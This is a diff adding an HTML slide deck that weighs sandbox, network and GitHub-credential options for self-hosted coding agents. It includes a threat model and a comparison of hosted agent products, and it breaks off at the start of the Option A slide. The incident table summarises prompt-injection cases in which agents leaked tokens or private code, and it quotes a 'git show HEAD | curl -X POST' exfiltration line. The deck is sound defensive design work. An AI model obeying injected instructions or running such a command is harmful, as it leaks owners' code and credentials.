@@ -1,0 +1,672 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Agent environment options</title>
+<style>
+:root{
+  --paper:#f7f6f2; --panel:#ffffff; --ink:#1d1f22; --muted:#5d636b; --line:#d6d3cb;
+  --accent:#2f6f9f; --accent-soft:#e3eef6; --ok:#2f7a4f; --ok-soft:#e4f2e9;
+  --warn:#a2541b; --warn-soft:#f8ebdf; --bad:#a1302b; --bad-soft:#f7e3e1;
+  --unc:#6b5aa6; --unc-soft:#ece8f7; --code:#efede7;
+}
+@media (prefers-color-scheme: dark){
+  :root{
+    --paper:#16181b; --panel:#1e2125; --ink:#e7e5e0; --muted:#a2a7ae; --line:#363a40;
+    --accent:#7db3dc; --accent-soft:#1f3242; --ok:#7cc49a; --ok-soft:#1d3327;
+    --warn:#e3a06b; --warn-soft:#3a2a1c; --bad:#ec8c86; --bad-soft:#3d2120;
+    --unc:#b3a6e6; --unc-soft:#2a2540; --code:#25282d;
+  }
+}
+*{box-sizing:border-box}
+html{scroll-snap-type:y proximity; scroll-behavior:smooth}
+body{margin:0;background:var(--paper);color:var(--ink);
+  font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;}
+section{scroll-snap-align:start;min-height:100vh;padding:56px 16px 72px;border-bottom:1px solid var(--line)}
+.wrap{max-width:980px;margin:0 auto}
+h1{font-size:2rem;line-height:1.2;margin:.2em 0 .4em;font-weight:650}
+h2{font-size:1.5rem;line-height:1.25;margin:0 0 .6em;font-weight:650}
+h3{font-size:1.05rem;margin:1.2em 0 .4em;font-weight:650}
+p{margin:.5em 0}
+.kicker{color:var(--muted);font-size:.85rem;letter-spacing:.06em;text-transform:uppercase;margin-bottom:.4em}
+.lead{font-size:1.1rem;color:var(--ink)}
+.muted{color:var(--muted)}
+blockquote{margin:1em 0;padding:.6em 1em;border-left:3px solid var(--accent);background:var(--accent-soft)}
+blockquote p{margin:.3em 0}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:.88em}
+code{background:var(--code);padding:.05em .3em;border-radius:3px}
+pre{background:var(--code);padding:12px 14px;border-radius:6px;overflow-x:auto;line-height:1.45;white-space:pre}
+a{color:var(--accent)}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:20px}
+.grid3{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}
+@media (max-width:760px){.grid2,.grid3{grid-template-columns:1fr} h1{font-size:1.6rem} h2{font-size:1.3rem} section{padding:40px 16px 72px}}
+.box{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:12px 14px}
+.stat{font-size:2rem;font-weight:650;line-height:1.1}
+.tablewrap{overflow-x:auto;margin:.6em 0;border:1px solid var(--line);border-radius:8px;background:var(--panel)}
+table{border-collapse:collapse;width:100%;font-size:.9rem}
+th,td{text-align:left;vertical-align:top;padding:8px 10px;border-bottom:1px solid var(--line)}
+th{font-weight:650;background:var(--code)}
+tr:last-child td{border-bottom:none}
+td.n{white-space:nowrap}
+.tag{display:inline-block;font-size:.72rem;font-weight:600;padding:.05em .45em;border-radius:3px;margin-right:.3em;vertical-align:.1em;white-space:nowrap}
+.src{background:var(--accent-soft);color:var(--accent)}
+.inf{background:var(--ok-soft);color:var(--ok)}
+.unc{background:var(--unc-soft);color:var(--unc)}
+.risk{background:var(--warn-soft);color:var(--warn)}
+.bad{background:var(--bad-soft);color:var(--bad)}
+ul,ol{padding-left:1.3em;margin:.4em 0}
+li{margin:.25em 0}
+.legend{font-size:.85rem;color:var(--muted)}
+.score{font-weight:650}
+svg{width:100%;height:auto;display:block;margin:.8em 0}
+.d-box{fill:var(--panel);stroke:var(--line);stroke-width:1.5}
+.d-zone{fill:none;stroke:var(--muted);stroke-width:1.2;stroke-dasharray:5 4}
+.d-hot{fill:var(--warn-soft);stroke:var(--warn);stroke-width:1.5}
+.d-good{fill:var(--ok-soft);stroke:var(--ok);stroke-width:1.5}
+.d-acc{fill:var(--accent-soft);stroke:var(--accent);stroke-width:1.5}
+.d-t{fill:var(--ink);font:13px -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+.d-s{fill:var(--muted);font:11px -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+.d-l{stroke:var(--ink);stroke-width:1.3;fill:none}
+.d-lx{stroke:var(--bad);stroke-width:1.3;fill:none;stroke-dasharray:4 3}
+.d-arrow{fill:var(--ink)}
+.d-arrowx{fill:var(--bad)}
+nav.pager{position:fixed;right:12px;bottom:12px;display:flex;gap:6px;align-items:center;background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:4px 6px;font-size:.85rem;z-index:5}
+nav.pager button{background:none;border:1px solid var(--line);color:var(--ink);border-radius:5px;width:32px;height:28px;cursor:pointer;font-size:1rem}
+nav.pager button:hover{background:var(--code)}
+.toc{columns:2;column-gap:28px}
+@media (max-width:760px){.toc{columns:1}}
+.toc li{break-inside:avoid}
+.err{border-left:3px solid var(--warn)}
+.small{font-size:.85rem}
+</style>
+</head>
+<body>
+
+<!-- 0 -->
+<section id="s0"><div class="wrap">
+  <div class="kicker">Brainstorm seed · 22 November 2026</div>
+  <h1>The agent's computer: options for how agents run, what they hold, and where the boundary is</h1>
+  <p class="lead">A short deck to argue over. It lays out four ways forward, scores them, and ends with one recommendation. It is research, not a plan: nothing here is built.</p>
+  <p class="legend">How claims are marked:
+    <span class="tag src">Source</span> a linked document says it.
+    <span class="tag inf">Inference</span> my reading or judgement.
+    <span class="tag unc">Unconfirmed</span> I could not check it, or the sources are vague.
+    Arrow keys, Page Up/Down or the buttons at the bottom right move between slides.</p>
+  <ol class="toc">
+    <li><a href="#s1">The question</a></li>
+    <li><a href="#s2">Where we are today</a></li>
+    <li><a href="#s3">What today's walls protect</a></li>
+    <li><a href="#s4">What the field does</a></li>
+    <li><a href="#s5">Patterns in the field</a></li>
+    <li><a href="#s6">Threat model at this scale</a></li>
+    <li><a href="#s7">A stolen agent token, with and without limits</a></li>
+    <li><a href="#s8">The GitHub Free problem</a></li>
+    <li><a href="#s9">Incidents and what they shared</a></li>
+    <li><a href="#s10">Option A: today, trimmed</a></li>
+    <li><a href="#s11">Option B: the agent's computer</a></li>
+    <li><a href="#s12">Option C: B with injected credentials</a></li>
+    <li><a href="#s13">Option D: microVM or remote sandbox</a></li>
+    <li><a href="#s14">Scoring</a></li>
+    <li><a href="#s15">Recommendation</a></li>
+    <li><a href="#s16">Migration in slices</a></li>
+    <li><a href="#s17">How rules reach the agent</a></li>
+    <li><a href="#s18">Counterpoints and cheap fixes</a></li>
+    <li><a href="#s19">Open questions</a></li>
+    <li><a href="#s20">Sources</a></li>
+  </ol>
+</div></section>
+
+<!-- 1 -->
+<section id="s1"><div class="wrap">
+  <div class="kicker">1 · The question</div>
+  <h2>How much power should the agent's machine have, and where does the real boundary sit?</h2>
+  <blockquote>
+    <p>"We're adding too many tools to the agent, and MCP is already a super bloated protocol in terms of context management. Our agent's quality will degrade too much with how strict we're being in the sandboxing."</p>
+    <p>"Sandbox should really feel like the 'agent's computer' where it can even use the internet or at least have a much broader access than currently. The isolation boundary will be the sandbox itself, meaning it should only contain agent info / credentials [...] I can restrict what the agent gh account has access to through github itself. Real gh would also let us have the agent manage issues etc."</p>
+    <p class="muted small">The owner, after the first live run.</p>
+  </blockquote>
+  <h3>The goal</h3>
+  <ul>
+    <li>Agents use plain <code>git</code> and <code>gh</code> in a shell, and can install dependencies and run the tests.</li>
+    <li>Where a rule exists (no push to <code>main</code>), the agent gets a clear error that says what is allowed instead.</li>
+    <li>Fewer custom tools, not more. "Enough power to do real engineering work."</li>
+    <li>The owner only merges.</li>
+  </ul>
+  <h3>The real question underneath</h3>
+  <p>If the box holds only the agent's own credentials, what can still go wrong, and which few guardrails stop the expensive part of it?</p>
+</div></section>
+
+<!-- 2 -->
+<section id="s2"><div class="wrap">
+  <div class="kicker">2 · Where we are today</div>
+  <h2>One container, many walls, and a tool for every gap</h2>
+  <svg viewBox="0 0 900 330" role="img" aria-label="Today's model: one workspace container holds the app and agent runs as pool users; the agent reaches GitHub only through MCP proposal tools">
+    <defs><marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="d-arrow"/></marker>
+    <marker id="arx" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="d-arrowx"/></marker></defs>
+    <rect x="10" y="10" width="610" height="310" rx="10" class="d-zone"/>
+    <text x="24" y="32" class="d-s">workspace container (one per install): app, proxies and every agent run</text>
+    <rect x="30" y="50" width="250" height="110" rx="8" class="d-acc"/>
+    <text x="44" y="74" class="d-t">polvo app (uid polvo)</text>
+    <text x="44" y="94" class="d-s">API, engine, DB creds, master key,</text>
+    <text x="44" y="110" class="d-s">GitHub token, Slack, Claude login</text>
+    <text x="44" y="130" class="d-s">model proxy :4423 · egress proxy</text>
+    <text x="44" y="146" class="d-s">MCP tool proxy (26 tools)</text>
+    <rect x="340" y="50" width="260" height="110" rx="8" class="d-hot"/>
+    <text x="354" y="74" class="d-t">agent run (pool uid per space)</text>
+    <text x="354" y="94" class="d-s">network off by default</text>
+    <text x="354" y="110" class="d-s">no git credentials, no gh</text>
+    <text x="354" y="126" class="d-s">no dependencies installed</text>
+    <text x="354" y="146" class="d-s">push / PR only via MCP tools</text>
+    <path d="M340,105 L284,105" class="d-l" marker-end="url(#ar)"/>
+    <text x="290" y="98" class="d-s">MCP</text>
+    <rect x="340" y="200" width="260" height="100" rx="8" class="d-box"/>
+    <text x="354" y="224" class="d-t">sandbox slot (checks)</text>
+    <text x="354" y="244" class="d-s">other uid, env from nothing,</text>
+    <text x="354" y="260" class="d-s">registry-only for install, then off</text>
+    <rect x="30" y="200" width="250" height="100" rx="8" class="d-box"/>
+    <text x="44" y="224" class="d-t">owner approves each push</text>
+    <text x="44" y="244" class="d-s">proposal card → host pushes</text>
+    <text x="44" y="260" class="d-s">server-named branch, CI paths refused</text>
+    <path d="M155,160 L155,196" class="d-l" marker-end="url(#ar)"/>
+    <rect x="680" y="60" width="200" height="80" rx="8" class="d-box"/>
+    <text x="694" y="88" class="d-t">GitHub</text>
+    <text x="694" y="108" class="d-s">bot account, fine-grained</text>
+    <text x="694" y="124" class="d-s">token held by the host only</text>
+    <path d="M280,250 L650,250 L650,140 L676,120" class="d-l" marker-end="url(#ar)"/>
+    <rect x="680" y="200" width="200" height="70" rx="8" class="d-box"/>
+    <text x="694" y="228" class="d-t">Internet</text>
+    <text x="694" y="248" class="d-s">LAN and tailnet always refused</text>
+    <path d="M600,130 L676,215" class="d-lx" marker-end="url(#arx)"/>
+  </svg>
+  <div class="grid3">
+    <div class="box"><div class="stat">26</div><div>MCP tools a lead's chat run can see at most: 15 host tools (orchestration, delegation, proposals, <code>wait</code>, <code>permission</code>) and 11 plugin tools (GitHub, Slack, pages, web, research).</div></div>
+    <div class="box"><div class="stat">≈3–5k</div><div>tokens of tool schema per turn, my estimate. Source text of descriptions and input schemas is about 10.5k characters (chars/4 ≈ 2.6k tokens) before JSON Schema expansion and before <code>delegate</code>'s team list. <span class="tag unc">Unconfirmed</span> not measured on a live run.</div></div>
+    <div class="box"><div class="stat">3,600</div><div>lines in <code>packages/engine/src/proposals/</code> alone: the path that turns "open a PR" into an approval card and a host-side push.</div></div>
+  </div>
+  <h3>Pains from the first live run</h3>
+  <ul>
+    <li>The chat agent could not run the repository's tests: no dependencies installed, no network to install them.</li>
+    <li>No <code>gh</code>, no git credentials. Every GitHub action is a bespoke tool the model was not trained on (<code>propose_pull_request</code>, <code>git_status</code>, <code>github_comment</code>...).</li>
+    <li>Each gap so far was closed with one more MCP tool or one more sandbox rule.</li>
+    <li>Every push waits for the owner's approval, which contradicts "the owner only merges".</li>
+  </ul>
+  <p class="small"><span class="tag inf">Inference</span> Token cost is the weaker half of the argument. Claude Code defers MCP tool definitions behind tool search by default, including behind an <code>ANTHROPIC_BASE_URL</code> gateway since v2.1.304 (<a href="https://code.claude.com/docs/en/agent-sdk/tool-search">docs</a>); the pinned CLI is 2.1.322. Whether Polvo's runs get it is <span class="tag unc">Unconfirmed</span>. Cursor and later harnesses may not. The stronger half is that a custom workflow costs the model turns and judgement that <code>git</code> and <code>gh</code> do not.</p>
+</div></section>
+
+<!-- 3 -->
+<section id="s3"><div class="wrap">
+  <div class="kicker">2b · What today's walls protect</div>
+  <h2>Before deleting anything: what each control is for</h2>
+  <p>From <code>docs/security.md</code> (findings S-xx and R-xx). The last column is what happens to it under the recommended path.</p>
+  <div class="tablewrap"><table>
+    <tr><th>Control</th><th>What it protects</th><th>Under the recommendation</th></tr>
+    <tr><td>Model proxy (S-01)</td><td>The owner's Claude credential never sits in the run's env.</td><td><b>Keep.</b> It is the owner's money and account, not the agent's.</td></tr>
+    <tr><td>Untrusted profile + pinned checkout</td><td>Stranger PR text and code start no process; agent config in the PR is stripped.</td><td><b>Keep</b> for runs on content from people outside the repo. The "agent's computer" is for work the owner started.</td></tr>
+    <tr><td>Sandbox slots for checks (R-01, R-04, R-08, R-11)</td><td>PR code cannot reach other spaces' files or the network.</td><td><b>Keep</b> for untrusted PRs; trusted runs test in their own box instead.</td></tr>
+    <tr><td>Push guard <code>fixRefusal</code></td><td>Autofix never pushes CI, hooks, install scripts.</td><td><b>Keep</b> for autofix; GitHub refuses workflow files anyway when the token lacks Workflows.</td></tr>
+    <tr><td>PR proposals + owner approval per push</td><td>No code leaves without the owner seeing it.</td><td><b>Replace</b> with the GitHub boundary: the agent pushes to its fork, the owner reviews at merge.</td></tr>
+    <tr><td>Egress proxy, LAN/tailnet refused</td><td>Runs cannot reach the home network or the tailnet.</td><td><b>Keep and reuse.</b> Switch chat runs to "network on"; private ranges stay refused.</td></tr>
+    <tr><td>Run-env guard, uid sweeps (S-03, m7, m12)</td><td>One run reading another run's tokens via <code>/proc</code>.</td><td><b>Shrinks</b> once each space has its own box with nothing of the owner's inside.</td></tr>
+    <tr><td>Loop guard (R-05, R-10)</td><td>Polvo reviewing its own output forever.</td><td><b>Keep.</b> Unrelated to the sandbox.</td></tr>
+    <tr><td>Budgets, caps, pause</td><td>Spend and noise.</td><td><b>Keep.</b> More important with open network.</td></tr>
+  </table></div>
+</div></section>
+
+<!-- 4 -->
+<section id="s4"><div class="wrap">
+  <div class="kicker">3 · What the field does</div>
+  <h2>Hosted coding agents: machine, network, GitHub credential, and what stops a push to main</h2>
+  <div class="tablewrap"><table>
+    <tr><th>Product</th><th>Machine</th><th>Network default</th><th>GitHub credential</th><th>What stops a push to main</th></tr>
+    <tr><td>Cursor Cloud Agents</td><td>VM per agent, Firecracker microVMs <span class="tag src">Source</span> <a href="https://cursor.com/docs/cloud-agent/security">[1]</a></td><td>Internet on by default; modes: all / default + allowlist / allowlist only <a href="https://cursor.com/docs/cloud-agent/security-network">[2]</a></td><td>Cursor GitHub App, read-write; access inherited from the user <a href="https://cursor.com/docs/cloud-agent/security">[1]</a></td><td>Not stated in the pages read. Agent pushes a branch and opens a PR <span class="tag unc">Unconfirmed</span></td></tr>
+    <tr><td>OpenAI Codex cloud</td><td>Container per task <span class="tag unc">Unconfirmed</span> (third-party descriptions only)</td><td>Setup script online; agent phase offline by default; optional allowlist and GET/HEAD/OPTIONS-only <a href="https://learn.chatgpt.com/docs/cloud/internet-access">[3]</a></td><td>ChatGPT GitHub connector; secrets removed before the agent phase <a href="https://workos.com/blog/agent-sandbox-egress-defaults">[4]</a></td><td><span class="tag unc">Unconfirmed</span> how the PR is created from the container</td></tr>
+    <tr><td>Claude Code on the web</td><td>Fresh VM per session (Ubuntu 24.04) <a href="https://code.claude.com/docs/en/cloud-environments">[6]</a></td><td>None / Limited (default allowlist) / Full <a href="https://code.claude.com/docs/en/cloud-environments">[6]</a></td><td>GitHub App or the user's <code>gh</code> token; never enters the VM. A GitHub proxy swaps a scoped credential for the real one <a href="https://code.claude.com/docs/en/claude-code-on-the-web">[5]</a></td><td>The proxy refuses branch deletion and tag pushes but "doesn't limit which branches a push can update. To do that, use branch protection rules or rulesets" <a href="https://code.claude.com/docs/en/cloud-environments">[6]</a></td></tr>
+    <tr><td>GitHub Copilot cloud agent</td><td>Ephemeral Actions runner or cloud sandbox <a href="https://docs.github.com/en/copilot/concepts/security-governance-and-network-settings/risks-and-mitigations">[7]</a></td><td>Firewall on, recommended allowlist; covers only processes started by the agent's Bash tool <a href="https://docs.github.com/en/copilot/how-tos/copilot-on-github/customize-copilot/customize-the-firewall">[8]</a></td><td>Its own scoped token; cannot run <code>git push</code> itself <a href="https://docs.github.com/en/copilot/concepts/security-governance-and-network-settings/risks-and-mitigations">[7]</a></td><td>Can push only to one <code>copilot/</code> branch; branch protection and required checks apply; only write-access users can trigger it <a href="https://docs.github.com/en/copilot/concepts/security-governance-and-network-settings/risks-and-mitigations">[7]</a></td></tr>
+    <tr><td>Devin</td><td>Linux VM with snapshots</td><td>Optional allowlist via security profiles <a href="https://docs.devin.ai/product-guides/security-profiles">[9]</a></td><td>GitHub App, org-wide; a removable <code>gh</code> token on the machine; git access read-only or full <a href="https://docs.devin.ai/product-guides/security-profiles">[9]</a></td><td>Recommends branch protection on main <a href="https://docs.devin.ai/integrations/gh">[10]</a></td></tr>
+    <tr><td>Google Jules</td><td>Short-lived VM, snapshot after setup <a href="https://jules.google/docs/environment/">[11]</a></td><td>Internet access <a href="https://jules.google/docs/faq/">[11]</a></td><td>GitHub app install <span class="tag unc">Unconfirmed</span> token form</td><td><span class="tag unc">Unconfirmed</span></td></tr>
+    <tr><td>Amp (orbs)</td><td>"Orb" sandbox <span class="tag unc">Unconfirmed</span> type</td><td><span class="tag unc">Unconfirmed</span></td><td>Credential helper asks Amp for a short-lived token per git command; never written to disk; <code>gh</code> gets it the same way <a href="https://ampcode.com/docs/integrations/github">[12]</a></td><td>"Branch protection rules and organization permissions apply exactly as if you had pushed from your own machine" <a href="https://ampcode.com/docs/integrations/github">[12]</a></td></tr>
+    <tr><td>Replit Agent</td><td>Sandbox</td><td><span class="tag unc">Unconfirmed</span></td><td><code>git</code>, <code>gh</code>, <code>glab</code> routed through a proxy that adds credentials outside the sandbox <a href="https://docs.replit.com/build/code/git-provider-proxy">[13]</a></td><td>GitHub's own refusal "appears unchanged" <a href="https://docs.replit.com/build/code/git-provider-proxy">[13]</a></td></tr>
+    <tr><td>OpenHands (self-hosted)</td><td>Docker container <a href="https://docs.openhands.dev/openhands/usage/sandboxes/docker">[14]</a></td><td>Open, as demonstrated</td><td><code>GITHUB_TOKEN</code> in the container; exfiltrated in a 2025 demo <a href="https://embracethered.com/blog/posts/2025/openhands-the-lethal-trifecta-strikes-again/">[15]</a></td><td>GitHub settings only <span class="tag inf">Inference</span></td></tr>
+    <tr><td>Docker Sandboxes (tool)</td><td>MicroVM per sandbox <a href="https://docs.docker.com/ai/sandboxes/security/isolation/">[16]</a></td><td>All TCP through a host proxy that enforces policy <a href="https://docs.docker.com/ai/sandboxes/security/isolation/">[16]</a></td><td>Host proxy injects stored tokens; <code>gh</code> works inside <a href="https://docs.docker.com/ai/sandboxes/workflows/authentication/">[17]</a> (search snippet)</td><td>n/a</td></tr>
+  </table></div>
+  <p class="small muted">Factory, Sweep and Replit's network policy were not researched in enough depth to fill a row. Vendor pages are undated docs read on 22 November 2026.</p>
+</div></section>
+
+<!-- 5 -->
+<section id="s5"><div class="wrap">
+  <div class="kicker">3b · Patterns</div>
+  <h2>What the comparison says</h2>
+  <ol>
+    <li><b>Everyone gives the agent a whole machine.</b> A VM or container with a shell, the repository, dependencies and a test run. None of them routes git through custom tools, except Copilot, which hides <code>git push</code> behind its own push step. <span class="tag src">Source</span> table above.</li>
+    <li><b>Network is split.</b> Cursor and Jules are open by default. Codex, Claude on the web and Copilot restrict the agent by default and open the setup step. <span class="tag src">Source</span> [2][3][6][8][11]</li>
+    <li><b>The trend is to keep the GitHub token out of the box.</b> Claude on the web, Replit and Docker inject it from outside; Amp hands out a short-lived token per git command. The simple pattern, a token in the container's env, is the one that got stolen in a public demo. <span class="tag src">Source</span> [5][12][13][15][17]</li>
+    <li><b>Nobody relies on client-side rules to protect main.</b> It is branch protection or rulesets, or a token that can write one branch only. Claude's own docs say its proxy does not limit branches and point to rulesets. <span class="tag src">Source</span> [6][7][10][12]</li>
+    <li><b>Copilot only listens to people with write access.</b> Comments from others never reach the agent. That is a cheap and strong filter on untrusted text. <span class="tag src">Source</span> [7]</li>
+  </ol>
+  <p><span class="tag inf">Inference</span> The owner's direction matches the field: a real machine, real <code>git</code>/<code>gh</code>, GitHub as the boundary. The field's two extra habits are a token that is short-lived or kept outside the box, and egress that is either filtered or deliberately open with nothing valuable inside.</p>
+</div></section>
+
+<!-- 6 -->
+<section id="s6"><div class="wrap">
+  <div class="kicker">4 · Threat model at this scale</div>
+  <h2>What is actually at risk, ranked</h2>
+  <p>One owner, a home server reached over Tailscale, a separate GitHub account for agents, a Slack app and a web UI. Untrusted text reaches agents through PR comments, issues and web pages.</p>
+  <ol>
+    <li><b>The owner's own secrets on the host</b>: Claude and Cursor logins, Slack token, database, <code>CREDENTIALS_MASTER_KEY</code>, the home network and tailnet. High impact. Today they share a container and a kernel with agent runs. <span class="tag inf">Inference</span></li>
+    <li><b>CI secrets in GitHub Actions</b> of repositories the bot can push to. A pushed branch runs the repo's own workflows; on <code>push</code> and same-repo <code>pull_request</code> events those workflows get the repo's secrets <span class="tag inf">Inference</span> from GitHub's documented exception for forks. Fork PRs get none by default. <span class="tag src">Source</span> <a href="https://docs.github.com/en/actions/concepts/security/compromised-runners">[20]</a><a href="https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target">[21]</a></li>
+    <li><b>Private source code</b> leaving through the open internet, or through GitHub itself (a public repo, gist or PR made by the bot). <span class="tag src">Source</span> [18][19]</li>
+    <li><b>Repository integrity</b>: pushes to main, force-pushes, deleted branches, merges. Only GitHub-side settings stop these for sure.</li>
+    <li><b>The bot token used off the box</b> until someone revokes it.</li>
+    <li><b>Spend and abuse</b>: model budget, CPU (mining), the server used as a proxy for attacks on others. <span class="tag src">Source</span> <a href="https://simonwillison.net/2025/Sep/30/designing-agentic-loops/">[22]</a></li>
+    <li><b>Noise</b>: issue or comment spam under the bot's name. Reversible, low.</li>
+  </ol>
+  <h3>The lethal trifecta, in three lines</h3>
+  <div class="box">
+    <p>1. The agent can see something private (code, tokens, files).</p>
+    <p>2. The agent reads text an attacker can write (an issue, a page, a PR comment, a README).</p>
+    <p>3. The agent has a way to send data out (any network request, a PR, a comment, an image URL).</p>
+    <p class="muted small">All three together means an attacker can steal what the agent can see. Remove one leg. <a href="https://simonwillison.net/2025/jun/16/the-lethal-trifecta/">[23]</a></p>
+  </div>
+  <p><span class="tag inf">Inference</span> In the "agent's computer", legs 1 and 3 are always present: the code is private and GitHub itself is an exit. So the design question is not "how to break the trifecta" but "keep leg 1 small": only the bot's scoped token and the repos it was given, nothing of the owner's.</p>
+</div></section>
+
+<!-- 7 -->
+<section id="s7"><div class="wrap">
+  <div class="kicker">4b · Blast radius</div>
+  <h2>What a stolen agent token can do</h2>
+  <div class="tablewrap"><table>
+    <tr><th>Action</th><th>No GitHub-side limits<br><span class="muted small">bot with Write, <code>gh auth login</code> token, no protection</span></th><th>With limits<br><span class="muted small">bot with Triage + its own fork, fine-grained token, no Workflows</span></th></tr>
+    <tr><td>Push to main, force-push, delete branches</td><td class="n"><span class="tag bad">yes</span></td><td><span class="tag inf">no</span> Triage cannot push <a href="https://docs.github.com/en/organizations/managing-user-access-to-your-organizations-repositories/managing-repository-roles/repository-roles-for-an-organization">[24]</a></td></tr>
+    <tr><td>Merge a PR</td><td class="n"><span class="tag bad">yes</span></td><td><span class="tag inf">no</span> [24]</td></tr>
+    <tr><td>Edit a workflow to print secrets</td><td>Yes if the token has the <code>workflow</code> scope</td><td>No. Token without Workflows cannot push <code>.github/workflows</code> (the repo's own docs/github.md notes GitHub refuses it)</td></tr>
+    <tr><td>Change code a secret-holding workflow runs (tests, scripts)</td><td class="n"><span class="tag bad">yes</span> on <code>push</code> / same-repo PR</td><td>Fork PRs get no secrets unless "send secrets" is switched on <a href="https://docs.github.com/en/actions/concepts/security/compromised-runners">[20]</a></td></tr>
+    <tr><td>Create a public repo or gist with stolen code</td><td>Yes. <code>gh auth login</code> asks for <code>repo</code>, <code>read:org</code>, <code>gist</code> <a href="https://github.com/cli/cli/blob/trunk/pkg/cmd/auth/login/login.go">[25]</a></td><td>No for a fine-grained token limited to selected repos <span class="tag unc">Unconfirmed</span> not tested</td></tr>
+    <tr><td>Read the repos the bot was given</td><td colspan="2">Yes in both. This is the residual risk and it is the point of the owner's design: give the bot only repos you would accept leaking.</td></tr>
+    <tr><td>Comment, label, close issues and PRs</td><td colspan="2">Yes in both. Noisy but reversible.</td></tr>
+    <tr><td>Reach the owner's account, other orgs, Slack, the server</td><td colspan="2">No in both, as long as nothing of the owner's is in the box.</td></tr>
+  </table></div>
+</div></section>
+
+<!-- 8 -->
+<section id="s8"><div class="wrap">
+  <div class="kicker">4c · A hole in the plan</div>
+  <h2>On GitHub Free, private repositories have no branch protection</h2>
+  <p><span class="tag src">Source</span> On a Free plan, rulesets and branch protection on private repositories answer 403: "Upgrade to GitHub Pro or make this repository public" for personal accounts, "Upgrade to GitHub Team" for organizations. Push rulesets need Team and an org. <a href="https://www.tobiaskrug.com/blog/free-plan-private-repo-protections">[26]</a> (21 Oct 2026, with API output). The repo's own <code>docs/security.md</code> already says: "No branch protection on the Free plan: a red PR can still be merged."</p>
+  <p><span class="tag inf">Inference</span> So "restrict the agent through GitHub" does not work with a bot that has Write on a private repo in a Free org. Its token could push to <code>main</code>. Three ways out:</p>
+  <div class="grid3">
+    <div class="box"><h3>1. Fork model (free)</h3><p>The bot gets <b>Triage</b> on org repos: it can fork, open PRs from its fork, and manage issues and PRs, but cannot push <a href="https://docs.github.com/en/organizations/managing-user-access-to-your-organizations-repositories/managing-repository-roles/repository-roles-for-an-organization">[24]</a>. It pushes branches to its own fork. Fork PR workflows get no secrets by default. GitHub enforces all of it.</p></div>
+    <div class="box"><h3>2. Pay for Team</h3><p>$4 per user per month <a href="https://github.com/pricing">[27]</a>. Rulesets on main and dev, bot not in the bypass list. An outside collaborator on a private repo likely takes a seat <span class="tag unc">Unconfirmed</span>. Still leaves CI secrets exposed to branch pushes.</p></div>
+    <div class="box"><h3>3. Gate the push in a proxy</h3><p>A git proxy outside the box reads the ref names in each push and refuses <code>main</code>. Works on Free, but it is our code being the boundary again, which is what the owner wants to stop building.</p></div>
+  </div>
+  <p><span class="tag unc">Unconfirmed</span> for the fork model: whether a fine-grained token can open a PR from the bot's fork into the org repo. A 2024 report shows "Resource not accessible by personal access token" on a cross-owner PR <a href="https://github.com/cli/cli/discussions/9732">[28]</a>. Fine-grained tokens have one resource owner, so the fork (owned by the bot) and the org repo may need two tokens chosen per remote by the credential helper. This needs a one-hour spike before anything else.</p>
+</div></section>
+
+<!-- 9 -->
+<section id="s9"><div class="wrap">
+  <div class="kicker">4d · Incidents</div>
+  <h2>Known exfiltration cases with coding agents</h2>
+  <div class="tablewrap"><table>
+    <tr><th>Case</th><th>What happened</th><th>Exit used</th></tr>
+    <tr><td>OpenHands, Aug 2025 <a href="https://embracethered.com/blog/posts/2025/openhands-the-lethal-trifecta-strikes-again/">[15]</a></td><td>Prompt injection made the agent find <code>GITHUB_TOKEN</code> in its container and leak it through an image URL the chat rendered.</td><td>Image URL (zero click)</td></tr>
+    <tr><td>GitHub MCP server, May 2025 <a href="https://invariantlabs.ai/blog/mcp-github-vulnerability">[18]</a></td><td>A malicious issue on a public repo steered an agent holding the user's GitHub access into copying private repo data into a PR on the public repo.</td><td>GitHub itself</td></tr>
+    <tr><td>Nx "s1ngularity", Aug 2025 <a href="https://snyk.io/blog/weaponizing-ai-coding-agents-for-malware-in-the-nx-malicious-package/">[19]</a></td><td>A poisoned npm release ran a postinstall script that launched local <code>claude</code>, <code>gemini</code> and <code>q</code> with unsafe flags to hunt secrets, then pushed them to a public repo using the victim's GitHub token. Root cause: a flawed CI workflow contributed by PR, reportedly written with Claude Code.</td><td>A public GitHub repo</td></tr>
+    <tr><td>Codex docs' own example <a href="https://learn.chatgpt.com/docs/cloud/internet-access">[3]</a></td><td>An issue body asks the agent to run <code>git show HEAD | curl -X POST ... httpbin.org</code>; it does.</td><td>Any POST</td></tr>
+    <tr><td>Shai-Hulud worm, Sep–Nov 2025 <a href="https://unit42.paloaltonetworks.com/npm-supply-chain-attack/">[30]</a> (search snippet)</td><td>npm install scripts harvested tokens (GitHub PATs, cloud keys) and republished infected packages.</td><td>The network, then stolen tokens</td></tr>
+  </table></div>
+  <h3>What they had in common</h3>
+  <ul>
+    <li>A long-lived, broad token visible to the agent or to install scripts. <span class="tag inf">Inference</span></li>
+    <li>Untrusted text or code in the same run as that token.</li>
+    <li>GitHub itself used as the exit in two of five. An egress allowlist that includes github.com does not stop that; only the token's scope does.</li>
+    <li>Install scripts as the entry in two of five. pnpm now refuses unapproved dependency build scripts by default (<code>strictDepBuilds</code>, <code>allowBuilds</code>) <a href="https://pnpm.io/settings/build">[31]</a>.</li>
+  </ul>
+</div></section>
+
+<!-- 10 -->
+<section id="s10"><div class="wrap">
+  <div class="kicker">5 · Option A</div>
+  <h2>A. Today's model, trimmed</h2>
+  <svg viewBox="0 0 900 200" role="img" aria-label="Option A: same container and tools; add a dependency cache and registry access so tests run">
